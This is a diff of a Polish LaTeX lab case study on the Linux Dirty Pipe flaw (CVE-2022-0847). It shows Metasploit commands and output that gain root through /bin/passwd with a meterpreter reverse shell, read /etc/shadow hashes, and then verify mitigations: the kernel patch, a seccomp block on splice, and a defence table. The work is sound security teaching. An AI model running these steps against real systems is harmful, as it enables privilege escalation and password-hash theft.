-W kolejnym kroku przeprowadzono z maszyny Kali Linux (\mbox{\code{192.168.56.101}}) pełną eskalację za pomocą frameworka Metasploit (Listing \ref{lst:cs4-msf-escalation}). Najpierw modułem \code{ssh_login} zestawiono nieuprzywilejowaną sesję SSH (\code{SSH session 1}) dla konta \code{cs4user}, a następnie uruchomiono moduł lokalny \code{cve_2022_0847_dirtypipe} z celem \code{/bin/passwd} oraz ładunkiem zwrotnym \code{linux/x64/meterpreter/reverse_tcp}. Moduł wygenerował kod ELF (obcięty o pierwszy bajt \code{0x7f} i mieszczący się w pozostałej części pierwszej strony do 4095 B), nadpisał tymczasowo pamięć podręczną programu \code{/bin/passwd}, uruchomił go z bitem \code{SUID} i odtworzył oryginalne bajty binarki, otwierając sesję \code{Meterpreter session 2} w kontekście \code{root}.
+Następnie z maszyny Kali Linux (\mbox{\code{192.168.56.101}}) przeprowadzono eskalację w frameworku Metasploit (Listing \ref{lst:cs4-msf-escalation}). Najpierw modułem \code{auxiliary/scanner/ssh/ssh_login} zestawiono nieuprzywilejowaną sesję SSH dla konta \code{cs4user} (\code{SSH session 1}), a kolejno uruchomiono moduł \code{exploit/linux/local/cve_2022_0847_dirtypipe} ze wskazanym celem \code{/bin/passwd} oraz ładunkiem \code{linux/x64/meterpreter/reverse_tcp}. Moduł nadpisał tymczasowo w \textit{Page Cache} pierwszą stronę binarki \code{/bin/passwd} (od bajtu 1, z zachowaniem \code{0x7f}), uruchomił ją z bitem \code{SUID} i przywrócił oryginalne bajty, otwierając sesję \code{Meterpreter session 2} jako \code{root}.
 
 \noindent\begin{minipage}{\linewidth}
-\begin{lstlisting}[style=terminal, basicstyle=\ttfamily\scriptsize\linespread{0.92}\selectfont, aboveskip=0.5em, belowskip=0.5em, caption={Uzyskanie sesji wstępnej SSH i eskalacja uprawnień \texttt{cs4user -> root} modułem \texttt{cve\_2022\_0847\_dirtypipe}}, label={lst:cs4-msf-escalation}]
+\begin{lstlisting}[style=terminal, basicstyle=\ttfamily\scriptsize\linespread{0.90}\selectfont, aboveskip=0.4em, belowskip=0.4em, caption={Uzyskanie sesji wstępnej SSH i eskalacja uprawnień \texttt{cs4user -> root} modułem \texttt{cve\_2022\_0847\_dirtypipe}}, label={lst:cs4-msf-escalation}]
 msf > use auxiliary/scanner/ssh/ssh_login
 msf auxiliary(scanner/ssh/ssh_login) > set RHOSTS 192.168.56.102
-RHOSTS => 192.168.56.102
 msf auxiliary(scanner/ssh/ssh_login) > set USERNAME cs4user
-USERNAME => cs4user
 msf auxiliary(scanner/ssh/ssh_login) > set PASSWORD cs4-user-pass
-PASSWORD => cs4-user-pass
 msf auxiliary(scanner/ssh/ssh_login) > run
-[+] Success: 'cs4user:cs4-user-pass' 'uid=1001(cs4user) gid=1001(cs4user) groups=1001(cs4user) Linux cs4lab 5.15.20-051520-generic #202202050734 SMP Sat Feb 5 12:38:26 UTC 2022 x86_64 x86_64 x86_64 GNU/Linux '
+[+] Success: 'cs4user:cs4-user-pass' 'uid=1001(cs4user) ... Linux cs4lab 5.15.20-051520-generic x86_64'
 [*] SSH session 1 opened (192.168.56.101:34871 -> 192.168.56.102:22)
 msf auxiliary(scanner/ssh/ssh_login) > use exploit/linux/local/cve_2022_0847_dirtypipe
 msf exploit(linux/local/cve_2022_0847_dirtypipe) > set SESSION 1
-SESSION => 1
 msf exploit(linux/local/cve_2022_0847_dirtypipe) > set LHOST 192.168.56.101
-LHOST => 192.168.56.101
 msf exploit(linux/local/cve_2022_0847_dirtypipe) > set LPORT 4444
-LPORT => 4444
 msf exploit(linux/local/cve_2022_0847_dirtypipe) > set SUID_BINARY_PATH /bin/passwd
-SUID_BINARY_PATH => /bin/passwd
 msf exploit(linux/local/cve_2022_0847_dirtypipe) > run -z
 [*] Started reverse TCP handler on 192.168.56.101:4444
 [*] Running automatic check ("set AutoCheck false" to disable)
@@ -209,13 +142,13 @@ msf exploit(linux/local/cve_2022_0847_dirtypipe) > run -z
 
 \section{Analiza poeksploatacyjna}\label{sec:cs4-analiza-poeksploatacyjna}
 
-\lead{Przejęcie kontekstu \texttt{UID 0}, odczyt \texttt{/etc/shadow} i weryfikacja funkcji skrótu}
-Z poziomu uzyskanej sesji \code{Meterpreter session 2} zweryfikowano identyfikator użytkownika (\code{getuid -> root}), maski uprawnień procesu w \code{/proc/self/status} oraz odczytano chronione rekordy z pliku \code{/etc/shadow} (Listing \ref{lst:cs4-postexploit}). Polecenie \code{id} potwierdziło przejęcie kontekstu \code{uid=0(root)} (przy zachowaniu \code{gid=1001(cs4user)} odziedziczonego z powłoki wywołującej), a maski \code{CapPrm}, \code{CapEff} i \code{CapBnd} przyjęły pełną wartość \code{000001ffffffffff}, zawierającą m.in. \code{CAP_DAC_OVERRIDE} oraz \code{CAP_DAC_READ_SEARCH}. Aktywne w Ubuntu domyślne profile AppArmor (37 profili w trybie \textit{enforce}) nie obejmują nieprofilowanej powłoki administratora (\textit{unconfined}), dlatego nie zablokowały eksfiltracji skrótów z \code{/etc/shadow} \cite{kernel-lsm}.
+\lead{Weryfikacja uprawnień i odczyt pliku \texttt{/etc/shadow}}
+W sesji \code{Meterpreter session 2} sprawdzono tożsamość procesu, odczytano maski przywilejów z \code{/proc/self/status} oraz zawartość pliku \code{/etc/shadow} (Listing \ref{lst:cs4-postexploit}). Polecenie \code{id} potwierdziło przejęcie \code{UID 0} (\code{root}) przy zachowaniu \code{GID 1001} (\code{cs4user}), a maski \code{CapPrm}, \code{CapEff} i \code{CapBnd} przyjęły wartość \code{000001ffffffffff}. Ponieważ domyślne profile AppArmor (37 w trybie \textit{enforce}) nie ograniczają nieprofilowanej powłoki administratora, nie zablokowały dostępu do bazy haseł \cite{kernel-lsm}.
 
-Wszystkie trzy rekordy kont (\code{root}, \code{cs4admin}, \code{cs4user}) wykorzystują funkcję skrótu \code{yescrypt} (\code{$y$j9T$}) z unikalną solą kryptograficzną \cite{libxcrypt-crypt}. Zastosowanie funkcji pamięciowo-trudnej znacząco podnosi koszt ataków słownikowych offline na akceleratorach GPU w porównaniu ze starszym algorytmem \code{SHA-512-crypt} (\code{$6$}). Poprawność wykradzionych parametrów potwierdzono narzędziem \code{mkpasswd -m yescrypt} dla haseł laboratoryjnych kont \code{root} (sól \code{FLoASt.hgr9NodqQxoivE/}) oraz \code{cs4user} (sól \code{CS6MZVceyrPTqV5QM2RM6/}), uzyskując skróty identyczne co do znaku (Listing \ref{lst:cs4-postexploit}). Ponieważ proces uzyskał pełne \code{UID 0}, zagrożona jest także integralność systemu plików - zapis do \code{/etc/shadow} z tej sesji przechodzi już przez standardową ścieżkę VFS z zapaleniem \code{PG_dirty} i trwałym zapisem na nośniku \code{ext4}.
+Wszystkie trzy rekordy (\code{root}, \code{cs4admin}, \code{cs4user}) korzystają z opisanej w Sekcji \ref{sec:ochrona-bazy-hasel} pamięciowo-trudnej funkcji skrótu \code{yescrypt} (\code{$y$j9T$}) z unikalną solą \cite{libxcrypt-crypt}. Zgodność pozyskanych soli potwierdzono narzędziem \code{mkpasswd -m yescrypt} dla kont \code{root} oraz \code{cs4user}, uzyskując identyczne skróty. Uzyskanie pełnego \code{UID 0} zagraża integralności bazy haseł - zapis do \code{/etc/shadow} z tej sesji przechodzi już przez standardową ścieżkę VFS z trwałym zapisem na nośniku \code{ext4}.
 
 \noindent\begin{minipage}{\linewidth}
-\begin{lstlisting}[style=terminal, basicstyle=\ttfamily\scriptsize\linespread{0.92}\selectfont, aboveskip=0.5em, belowskip=0.5em, caption={Weryfikacja kontekstu \texttt{UID 0}, odczyt \texttt{/etc/shadow} oraz weryfikacja parametrów \texttt{yescrypt} narzędziem \texttt{mkpasswd}}, label={lst:cs4-postexploit}]
+\begin{lstlisting}[style=terminal, basicstyle=\ttfamily\scriptsize\linespread{0.95}\selectfont, aboveskip=0.5em, belowskip=0.5em, breakatwhitespace=true, caption={Weryfikacja kontekstu \texttt{UID 0}, odczyt \texttt{/etc/shadow} oraz weryfikacja skrótów \texttt{yescrypt} narzędziem \texttt{mkpasswd}}, label={lst:cs4-postexploit}]
 msf exploit(linux/local/cve_2022_0847_dirtypipe) > sessions -i 2 -C "getuid"
 [*] Running 'getuid' on meterpreter session 2 (192.168.56.102)
 Server username: root
@@ -237,39 +170,19 @@ $y$j9T$CS6MZVceyrPTqV5QM2RM6/$wCgdYVKieUrQ166Yo2R.qwlRwzdFFDG3TaisWGl1x.1
 \end{lstlisting}
 \end{minipage}
 
-\lead{Ulotność modyfikacji w Page Cache a trwałość śladów na dysku}
-Porównanie wektora Dirty Pipe z ucieczką z kontenera (Sekcja \ref{sec:cs3-analiza-poeksploatacyjna}) wskazuje na istotną różnicę poeksploatacyjną na poziomie pamięci podręcznej. W standardowej ścieżce zapisu VFS wywołanie \code{write(2)} uruchamia funkcję \code{mark_page_dirty()}, ustawiając na zmodyfikowanej stronie flagę \code{PG_dirty}, co zleca wątkom jądra synchronizację z nośnikiem \code{ext4}. W przypadku \code{CVE-2022-0847} funkcja \code{pipe_write()} omija ścieżkę zapisu VFS i nie ustawia bitu \code{PG_dirty} \cite{kellermann-dirtypipe}. Dopóki inny uprawniony proces nie zapisze tej samej strony, modyfikacja jest natychmiast widoczna w całym systemie poprzez wspólny \textit{Page Cache}, lecz nie zostawia śladu w blokach na dysku i znika po restarcie lub opróżnieniu buforów (co potwierdzono w Listingu \ref{lst:cs4-cache-audit}).
-
-Dodatkową weryfikację rezydentności stron wykonano narzędziem \code{fincore} dla plików \code{/etc/passwd}, \code{/etc/shadow} oraz \code{/bin/passwd} (Listing \ref{lst:cs4-pagecache-shadow}). Przed opróżnieniem pamięci podręcznej program \code{/bin/passwd} zajmował w RAM 15 stron (\code{60K}), a po wywołaniu \code{sudo sysctl vm.drop_caches=3} jego licznik spadł do \code{0B}. Pliki \code{/etc/passwd} oraz \code{/etc/shadow} w tym samym odczycie zachowały po 1 stronie (\code{4K}), ponieważ uruchomienie kolejnego polecenia przez \code{sudo} wywołało moduł PAM i natychmiast wczytało oba pliki z dysku z powrotem do \textit{Page Cache}.
-
-\noindent\begin{minipage}{\linewidth}
-\begin{lstlisting}[style=terminal, basicstyle=\ttfamily\scriptsize\linespread{0.92}\selectfont, aboveskip=0.5em, belowskip=0.5em, caption={Weryfikacja rezydentności stron w \textit{Page Cache} (\texttt{fincore})}, label={lst:cs4-pagecache-shadow}]
-cs4admin@cs4lab:~$ cat /etc/passwd > /dev/null && /bin/passwd --help > /dev/null 2>&1
-cs4admin@cs4lab:~$ sudo fincore /etc/passwd /etc/shadow /bin/passwd
-  RES PAGES  SIZE FILE
-   4K     1  1.8K /etc/passwd
-   4K     1  1.1K /etc/shadow
-  60K    15 58.6K /bin/passwd
-cs4admin@cs4lab:~$ sudo sysctl vm.drop_caches=3
-vm.drop_caches = 3
-cs4admin@cs4lab:~$ sudo fincore /etc/passwd /etc/shadow /bin/passwd
-RES PAGES SIZE FILE
- 4K     1  1.8K /etc/passwd
- 4K     1  1.1K /etc/shadow
- 0B     0 58.6K /bin/passwd
-\end{lstlisting}
-\end{minipage}
+\lead{Ulotność modyfikacji w \textit{Page Cache} a trwałość śladów}
+W porównaniu z ucieczką z kontenera (Sekcja \ref{sec:cs3-analiza-poeksploatacyjna}), gdzie zapis przez \code{openat(2)} ustawia flagę \code{PG_dirty = 1} i utrwala zmianę na dysku \code{ext4}, funkcja \code{pipe_write()} w \code{CVE-2022-0847} omija ścieżkę zapisu VFS (\code{mark_page_dirty()}) i nie oznacza strony jako zmodyfikowanej \cite{kellermann-dirtypipe}. Dopóki uprawniony proces nie zapisze tej samej strony, zmiana jest widoczna w całym systemie poprzez wspólny \textit{Page Cache}, lecz znika po restarcie lub opróżnieniu buforów (co potwierdzono w Listingu \ref{lst:cs4-cache-audit}), przez co nie zostawia śladu w blokach dyskowych.
 
 \section{Mitygacja podatności i weryfikacja zabezpieczeń}\label{sec:cs4-mitygacja}
 
-\lead{Poprawka źródłowa w \texttt{lib/iov\_iter.c} i dystrybucyjne jądra Ubuntu}
-Eliminacja przyczyny źródłowej \code{CVE-2022-0847} wymaga aktualizacji jądra Linux. Oficjalna łatka Maxa Kellermanna (commit \code{9d2231c5d74e} w głównym drzewie jądra, włączony do wydań stabilnych \code{5.16.11}, \code{5.15.25} oraz \code{5.10.102} i przeniesiony wstecznie do pakietów Ubuntu w biuletynie \code{USN-5317-1} \cite{kellermann-dirtypipe,torvalds-dirtypipe-commit,canonical-usn-5317-1}) dopisuje jawną inicjalizację \mbox{\code{buf->flags = 0}} w funkcjach \code{copy_page_to_iter_pipe()} oraz \code{push_pipe()} (Listing \ref{lst:cs4-kernel-patch}). Wyzerowanie pola \code{flags} w momencie podpinania strony \textit{Page Cache} przez \code{splice(2)} usuwa bit \code{PIPE_BUF_FLAG_CAN_MERGE}. Kolejne wywołanie \code{write(2)} w \code{pipe_write()} alokuje nową, prywatną stronę anonimową dla potoku zamiast nadpisywać stronę pliku w \textit{Page Cache} (Rysunek \ref{fig:cs4-mitigation}).
+\lead{Poprawka źródłowa w \texttt{lib/iov\_iter.c}}
+Usunięcie przyczyny źródłowej \code{CVE-2022-0847} wymaga aktualizacji jądra. Poprawka Maxa Kellermanna (commit \code{9d2231c5d74e}, włączony do wydań \mbox{\code{5.16.11}}, \mbox{\code{5.15.25}} i \mbox{\code{5.10.102}} oraz przeniesiony wstecznie do Ubuntu w biuletynie \code{USN-5317-1} \cite{kellermann-dirtypipe,torvalds-dirtypipe-commit,canonical-usn-5317-1}) dodaje jawną inicjalizację \mbox{\code{buf->flags = 0}} w funkcjach \code{copy_page_to_iter_pipe()} oraz \code{push_pipe()} (Listing \ref{lst:cs4-kernel-patch}). Wyzerowanie pola \code{flags} podczas podpinania strony przez \code{splice(2)} usuwa bit \code{PIPE_BUF_FLAG_CAN_MERGE}, więc kolejne wywołanie \code{write(2)} alokuje nową stronę anonimową dla potoku zamiast nadpisywać \textit{Page Cache} (Rysunek \ref{fig:cs4-mitigation}).
 
 \noindent\begin{minipage}{\linewidth}
-\begin{lstlisting}[style=code, language=C, caption={Poprawka inicjalizacji \texttt{buf->flags} w \texttt{lib/iov\_iter.c} (\texttt{9d2231c5d74e})}, label={lst:cs4-kernel-patch}]
+\begin{lstlisting}[style=code, language=C, basicstyle=\ttfamily\scriptsize\linespread{0.90}\selectfont, aboveskip=0.35em, belowskip=0.35em, caption={Poprawka inicjalizacji \texttt{buf->flags} w \texttt{lib/iov\_iter.c} (\texttt{9d2231c5d74e})}, label={lst:cs4-kernel-patch}]
 /* Fragment 1: copy_page_to_iter_pipe() w lib/iov_iter.c */
 buf->ops = &page_cache_pipe_buf_ops;
-buf->flags = 0;          /* wyzerowanie pozostalych flag, w tym PIPE_BUF_FLAG_CAN_MERGE */
+buf->flags = 0;          /* wyzerowanie flag (w tym CAN_MERGE) */
 get_page(page);
 buf->page = page;
 buf->offset = offset;
@@ -277,53 +190,36 @@ buf->len = bytes;
 
 /* Fragment 2: push_pipe() w lib/iov_iter.c */
 buf->ops = &default_pipe_buf_ops;
-buf->flags = 0;          /* zapobieganie dziedziczeniu flag ze zwolnionego slotu potoku */
+buf->flags = 0;          /* brak dziedziczenia flag ze slotu */
 buf->page = page;
 buf->offset = 0;
 buf->len = 0;
 \end{lstlisting}
 \end{minipage}
 
-\TikzFigure[0.95]{cs4/dirtypipe_mitigation.tex}{Mechanizm neutralizacji podatności Dirty Pipe w jądrze Linux poprzez wyzerowanie pola \texttt{buf->flags} podczas operacji \texttt{splice(2)}.}{fig:cs4-mitigation}
+\TikzFigure[0.90]{cs4/dirtypipe_mitigation.tex}{Mechanizm neutralizacji podatności Dirty Pipe w jądrze Linux poprzez wyzerowanie pola \texttt{buf->flags} podczas operacji \texttt{splice(2)}.}{fig:cs4-mitigation}
 
-\lead{Weryfikacja dwóch warstw obrony: filtr \texttt{seccomp-bpf} oraz załatane jądro \texttt{5.15.0-203-generic}}
-Po przywróceniu czystego stanu maszyny \code{cs4lab} zweryfikowano empirycznie dwie warstwy mitygacji (Listing \ref{lst:cs4-mitigation-tests}):
+\lead{Weryfikacja warstw obrony: filtr \texttt{seccomp-bpf} i załatane jądro}
+Po przywróceniu czystego stanu \code{cs4lab} zweryfikowano dwie warstwy ochrony (Listing \ref{lst:cs4-mitigation-tests}):
 \begin{enumerate}
-    \item \textbf{Filtrowanie wywołań systemowych (\code{seccomp-bpf}) na niezałatanym jądrze \code{5.15.20}:} uruchomiono audytor z flagą \code{--seccomp}, która instaluje regułę \code{SCMP_ACT_ERRNO(EPERM)} dla wywołania \code{splice(2)}. Jądro odrzuciło wywołanie przed wejściem do \code{lib/iov_iter.c} z błędem \code{Operation not permitted (errno=1)}, pozostawiając plik \code{/var/tmp/ro_audit_target} (\code{0444}) nienaruszonym. Metoda ta skutecznie chroni kontenery i piaskownice niewymagające bezkopiowego transferu danych przez potoki.
-    \item \textbf{Przełączenie GRUB na załatane jądro dystrybucyjne \code{5.15.0-203-generic}:} na maszynie \code{cs4lab} porównano obrazy w \code{/boot} oraz zainstalowany pakiet jądra \code{linux-image-5.15.0-203-generic} (\code{5.15.0-203.213}) z kanału \code{jammy-security} (Listing \ref{lst:cs4-kernel-packages}), po czym przełączono rozruch w GRUB na to jądro. Ponowne uruchomienie programu \code{pagecache_pipe_audit} wykazało brak modyfikacji zawartości \code{/var/tmp/ro_audit_target}, ponieważ zapis do potoku trafił do nowej strony anonimowej.
+    \item \textbf{Filtr \code{seccomp-bpf} na jądrze \code{5.15.20}:} flaga \code{--seccomp} w \code{pagecache_pipe_audit} instaluje regułę \code{SCMP_ACT_ERRNO(EPERM)} dla \code{splice(2)}, odrzucając wywołanie przed \code{iov_iter.c} (\code{EPERM}) i chroniąc \code{/var/tmp/ro_audit_target}.
+    \item \textbf{Załatane jądro dystrybucyjne \code{5.15.0-203-generic}:} po sprawdzeniu pakietu (\mbox{\code{5.15.0-203.213}}, \code{jammy-security}) i przełączeniu GRUB zapis z \code{pagecache_pipe_audit} trafił do prywatnej strony potoku, pozostawiając plik testowy bez zmian.
 \end{enumerate}
 
-\noindent\begin{minipage}{\linewidth}
-\begin{lstlisting}[style=terminal, basicstyle=\ttfamily\scriptsize\linespread{0.92}\selectfont, aboveskip=0.5em, belowskip=0.5em, caption={Porównanie podatnego obrazu \texttt{5.15.20} z załatanym pakietem dystrybucyjnym \texttt{linux-image-5.15.0-203-generic} na maszynie \texttt{cs4lab}}, label={lst:cs4-kernel-packages}]
-cs4admin@cs4lab:~$ ls -lh /boot/vmlinuz-*
--rw------- 1 root root 12M Oct 23 12:50 /boot/vmlinuz-5.15.0-203-generic
--rw------- 1 root root 11M Feb  5  2022 /boot/vmlinuz-5.15.20-051520-generic
-cs4admin@cs4lab:~$ dpkg -l 'linux-image-[0-9]*' | grep '^ii'
-ii  linux-image-5.15.0-203-generic     5.15.0-203.213 amd64        Signed kernel image generic
-cs4admin@cs4lab:~$ apt-cache policy linux-image-5.15.0-203-generic
-linux-image-5.15.0-203-generic:
-  Installed: 5.15.0-203.213
-  Candidate: 5.15.0-203.213
-  Version table:
- *** 5.15.0-203.213 500
-        500 http://archive.ubuntu.com/ubuntu jammy-updates/main amd64 Packages
-        500 http://security.ubuntu.com/ubuntu jammy-security/main amd64 Packages
-        100 /var/lib/dpkg/status
-\end{lstlisting}
-\end{minipage}
-
-Na załatanym jądrze \code{5.15.0-203-generic} ponowiono także próbę eskalacji modułem \code{cve_2022_0847_dirtypipe} z maszyny Kali Linux (Listing \ref{lst:cs4-mitigation-tests}). Moduł zakończył wykonanie komunikatem \code{Exploit completed, but no session was created}, a jedyną aktywną sesją pozostała nieuprzywilejowana powłoka SSH \code{cs4user}. W przebiegu testu uwidoczniło się ograniczenie automatycznej procedury sprawdzającej modułu (\code{check}): parser \code{Rex::Version} odczytał wyłącznie bazowy prefiks gałęzi (\code{5.15.0 < 5.15.25}), pomijając numer ABI dystrybucji Ubuntu (\code{-203}) i zgłaszając fałszywie pozytywny komunikat \code{The target appears to be vulnerable}, mimo że jądro posiadało wbudowaną poprawkę \mbox{\code{buf->flags = 0}} i odrzuciło eskalację.
+Ponowna próba eskalacji modułem \code{cve_2022_0847_dirtypipe} z Kali Linux na jądrze \code{5.15.0-203-generic} zakończyła się komunikatem \code{Exploit completed, but no session was created}, pozostawiając jedynie sesję SSH \code{cs4user} (Listing \ref{lst:cs4-mitigation-tests}). Procedura \code{check} zgłosiła jednak fałszywy alarm (\code{The target appears to be vulnerable}), gdyż \code{Rex::Version} porównał prefiks \code{5.15.0 < 5.15.25} bez ABI (\code{-203}).
 
 \noindent\begin{minipage}{\linewidth}
-\begin{lstlisting}[style=terminal, basicstyle=\ttfamily\scriptsize\linespread{0.92}\selectfont, aboveskip=0.5em, belowskip=0.5em, caption={Weryfikacja blokady \texttt{seccomp-bpf} na jądrze \texttt{5.15.20} oraz odporności załatanego jądra \texttt{5.15.0-203-generic}}, label={lst:cs4-mitigation-tests}]
-# Warstwa 1: Blokada wywolania splice(2) przez seccomp-bpf na jadrze 5.15.20
+\begin{lstlisting}[style=terminal, basicstyle=\ttfamily\scriptsize\linespread{0.86}\selectfont, aboveskip=0.3em, belowskip=0.3em, caption={Weryfikacja filtru \texttt{seccomp-bpf} i załatanego jądra \texttt{5.15.0-203-generic}}, label={lst:cs4-mitigation-tests}]
+# Warstwa 1: Blokada wywołania splice(2) przez seccomp-bpf na jądrze 5.15.20
 cs4user@cs4lab:~$ ./pagecache_pipe_audit --seccomp
 [*] Page Cache Audit (uid=1001, seccomp=splice->EPERM)
 [+] Before : "ORIGINAL_DISK_RECORD_READONLY_0444"
 [BLOCKED] splice(2) rejected: Operation not permitted (errno=1)
 [+] After  : "ORIGINAL_DISK_RECORD_READONLY_0444"
 
-# Warstwa 2: Weryfikacja na zalatanym jadrze dystrybucyjnym 5.15.0-203-generic
+# Warstwa 2: Weryfikacja na załatanym jądrze dystrybucyjnym 5.15.0-203-generic
+cs4admin@cs4lab:~$ dpkg -l 'linux-image-[0-9]*' | grep '^ii'
+ii  linux-image-5.15.0-203-generic     5.15.0-203.213 amd64        Signed kernel image generic
 cs4admin@cs4lab:~$ uname -a
 Linux cs4lab 5.15.0-203-generic #213-Ubuntu SMP Fri Oct 23 13:21:06 UTC 2026 x86_64 x86_64 x86_64 GNU/Linux
 cs4user@cs4lab:~$ ./pagecache_pipe_audit
@@ -331,7 +227,7 @@ cs4user@cs4lab:~$ ./pagecache_pipe_audit
 [+] Before : "ORIGINAL_DISK_RECORD_READONLY_0444"
 [+] After  : "ORIGINAL_DISK_RECORD_READONLY_0444"
 
-# Re-test modulem Metasploit z Kali Linux przeciwko cs4user na jadrze 5.15.0-203-generic
+# Ponowny test modułem Metasploit z Kali Linux przeciwko cs4user na jądrze 5.15.0-203-generic
 msf exploit(linux/local/cve_2022_0847_dirtypipe) > run -z
 [*] Started reverse TCP handler on 192.168.56.101:4444
 [*] Running automatic check ("set AutoCheck false" to disable)
@@ -346,21 +242,23 @@ msf exploit(linux/local/cve_2022_0847_dirtypipe) > sessions -l
 \end{minipage}
 
 \lead{Obrona warstwowa i rekomendacje dodatkowe}
-Poza aktualizacją jądra (w tym bezrestartowymi poprawkami \textit{Canonical Livepatch} lub \code{kpatch}) i filtrowaniem \code{seccomp-bpf} dla procesów izolowanych, dodatkową redukcję powierzchni ataku zapewniają: ograniczenie liczby binariów \code{SUID} oraz montowanie wydzielonych partycji z opcją \code{nosuid} (zamykające ścieżkę nadpisania plików wykonywalnych ELF, choć niechroniące czytelnego globalnie \code{/etc/passwd}), a także monitorowanie wywołań systemowych w warstwie VFS przez \code{auditd} (z uwagi na brak bitu \code{PG_dirty} narzędzia kontroli integralności badające wyłącznie bloki dyskowe mogą nie wykryć tymczasowych zmian w \textit{Page Cache}). Zestawienie mechanizmów obronnych wobec \code{CVE-2022-0847} przedstawiono w Tabeli \ref{tab:cs4-mitygacje}.
+Poza aktualizacją jądra (lub poprawkami \textit{Livepatch}) i filtrowaniem \code{seccomp-bpf}, powierzchnię ataku ograniczają: redukcja binariów \code{SUID} i montowanie partycji z opcją \code{nosuid} (zamykające wektor ELF, lecz niechroniące \code{/etc/passwd}) oraz monitorowanie VFS przez \code{auditd}, ponieważ przy \code{PG_dirty = 0} skanery dysku nie wykrywają zmian w \textit{Page Cache} (Tabela \ref{tab:cs4-mitygacje}).
 
+\vspace{-0.4em}
 \begin{table}[H]
   \centering
-  \caption{Ocena skuteczności mechanizmów obronnych wobec wektora eksploatacji jądra Dirty Pipe (\texttt{CVE-2022-0847})}\label{tab:cs4-mitygacje}
+  \caption{Porównanie mechanizmów mitygujących podatność \texttt{CVE-2022-0847}}\label{tab:cs4-mitygacje}
   \tablefont
-  \begin{tabularx}{\linewidth}{L{3.5cm} L{2.6cm} L{2.7cm} Y}
+  \renewcommand{\arraystretch}{0.88}
+  \begin{tabularx}{\linewidth}{L{3.60cm} L{2.70cm} L{2.55cm} Y}
     \toprule
-    \hcell{Mechanizm obronny} & \hcell{Warstwa systemu} & \hcell{Skuteczność wobec Dirty Pipe} & \hcell{Uzasadnienie techniczne i zakres ochrony} \\
+    \hcell{Mechanizm obronny} & \hcell{Warstwa} & \hcell{Status ochrony} & \hcell{Zakres i uwagi wdrożeniowe} \\
     \midrule
-    Mechanizmy ochrony pamięci CPU i jądra (\mbox{\code{KASLR}}, \mbox{\code{NX}}, \mbox{\code{SMEP}}/\mbox{\code{SMAP}}) & Sprzęt / Jądro (\textit{Ring 0}) & \xmark\ Nie chroni & Podatność stanowi błąd logiki flag bufora w VFS i nie wymaga wykonania kodu w \textit{Ring 0} \\
-    Standardowe DAC i domyślny AppArmor & Jądro (VFS / LSM) & \xmark\ Częściowa (tylko \mbox{\code{/etc/shadow}}) & Blokuje bezpośrednie \mbox{\code{open(/etc/shadow, O_RDONLY)}}, lecz dopuszcza odczyt \mbox{\code{/etc/passwd}} i binariów \mbox{\code{SUID}} \\
-    Redukcja \mbox{\code{SUID}} oraz montowanie \mbox{\code{nosuid}} & System plików / VFS & \xmark\ Częściowa (blokuje wektor ELF) & Uniemożliwia eskalację przez podmianę \mbox{\code{/bin/passwd}}, ale nie chroni przed modyfikacją \mbox{\code{/etc/passwd}} \\
-    Filtr \mbox{\code{seccomp-bpf}} (blokada \mbox{\code{splice(2)}}) & Brama \mbox{\code{syscall}} & \cmark\ Blokuje wektor (\mbox{\code{EPERM}}) & Odrzuca \mbox{\code{splice(2)}} przed wejściem do \mbox{\code{lib/iov_iter.c}}; potwierdzone w teście na jądrze \mbox{\code{5.15.20}} \\
-    Aktualizacja jądra /\newline \textit{Livepatch} (\mbox{\code{buf->flags = 0}}) & Jądro Linux (\mbox{\code{iov_iter.c}}) & \cmark\ Eliminuje podatność & Zerowanie \mbox{\code{buf->flags}} usuwa bit \mbox{\code{CAN_MERGE}} i separuje potoki od \textit{Page Cache}; potwierdzone na \mbox{\code{5.15.0-203}} \\
+    Ochrona pamięci (\code{KASLR}, \code{NX}, \code{SMEP}/\code{SMAP}) & Sprzęt / Jądro (\textit{Ring 0}) & \xmark\ Nie chroni & Błąd logiki w VFS nie wymaga wykonania kodu w \textit{Ring 0} \\
+    Standardowe DAC i AppArmor & Jądro (VFS / LSM) & \xmark\ Częściowa & Chroni \code{/etc/shadow}, lecz dopuszcza odczyt \code{/etc/passwd} i \code{SUID} \\
+    Redukcja \code{SUID} i \code{nosuid} & System plików & \xmark\ Częściowa & Blokuje wektor ELF (\code{/bin/passwd}), lecz nie chroni \mbox{\code{/etc/passwd}} \\
+    Filtr \code{seccomp-bpf} (\code{splice(2)}) & Brama \code{syscall} & \cmark\ Blokuje (\code{EPERM}) & Odrzuca \code{splice(2)} przed \mbox{\code{iov_iter.c}}; potwierdzone na \mbox{\code{5.15.20}} \\
+    Aktualizacja jądra / \textit{Livepatch} & Jądro (\mbox{\code{iov_iter.c}}) & \cmark\ Eliminuje błąd & Zeruje \code{buf->flags}; potwierdzone na \mbox{\code{5.15.0-203}} \\
     \bottomrule
   \end{tabularx}
 \end{table}
